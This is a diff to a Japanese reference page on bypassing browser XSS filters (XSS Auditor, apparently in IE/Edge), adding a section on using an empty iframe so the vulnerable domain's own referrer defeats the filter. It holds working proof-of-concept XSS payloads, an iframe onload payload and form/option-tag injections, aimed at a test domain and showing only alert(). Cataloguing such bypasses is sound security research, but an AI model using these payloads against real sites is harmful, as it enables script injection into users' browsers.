@@ -57,6 +57,7 @@ XSS Auditor、XSSフィルターのバイパスについてまとめたページ
       - [任意のURLを指定できる箇所でのバイパス](#任意のurlを指定できる箇所でのバイパス)
       - [脆弱なformへの送信前の状態をページ上に維持できる場合](#脆弱なformへの送信前の状態をページ上に維持できる場合)
       - [optionタグの利用](#optionタグの利用)
+      - [空のiframeの利用](#空のiframeの利用)
       - [リファラ偽装バグの利用(Edgeのみ)](#リファラ偽装バグの利用edgeのみ)
     - [formactionの利用(情報の取得のみ)](#formactionの利用情報の取得のみ)
     - [styleでの文字参照化した文字列の利用(styleの記述のみ)](#styleでの文字参照化した文字列の利用styleの記述のみ)
@@ -844,7 +845,7 @@ https://vulnerabledoma.in/bypass/form?q=%26%23x22%3B%3E%26%23x3C%3Bscript%3Ealer
 ```
 
 #### optionタグの利用
-攻撃可能条件: 
+攻撃可能条件:
 1. 任意のタグが書けるXSSがある
 2. そのXSSが既存のフォーム内にある
 
@@ -858,6 +859,25 @@ https://vulnerabledoma.in/bypass/form3?q=%3Cbutton%20formaction=form3%3ECLICK%3C
 <form action=submit>
 <button formaction=form3>CLICK<select name=q><option>&lt;script>alert(1)&lt;/script>
 </form>
+```
+#### 空のiframeの利用
+攻撃可能条件:
+1. 任意のタグが書けるXSSがある
+2. そのページがフレームへの埋め込みを許可している
+
+補足:
+
+XSSで空のiframeを作り、そのフレームへスクリプトを書いたURLをナビゲーションすると、脆弱なドメイン自身のリファラがつくことによりバイパスが起こる。
+
+参考URL:
+* http://www.cracking.com.ar/bugs/2016-07-14/
+
+PoC:
+
+https://l0.cm/bypass/ieedge_iframe.html
+```html
+<!-- Found by @magicmac2000 -->
+<iframe onload="contentWindow[0].location='//vulnerabledoma.in/bypass/text?q=<script>alert(location)</script>'" src="//vulnerabledoma.in/bypass/text?q=%3Ciframe%3E"></iframe>
 ```
 
 #### リファラ偽装バグの利用(Edgeのみ)
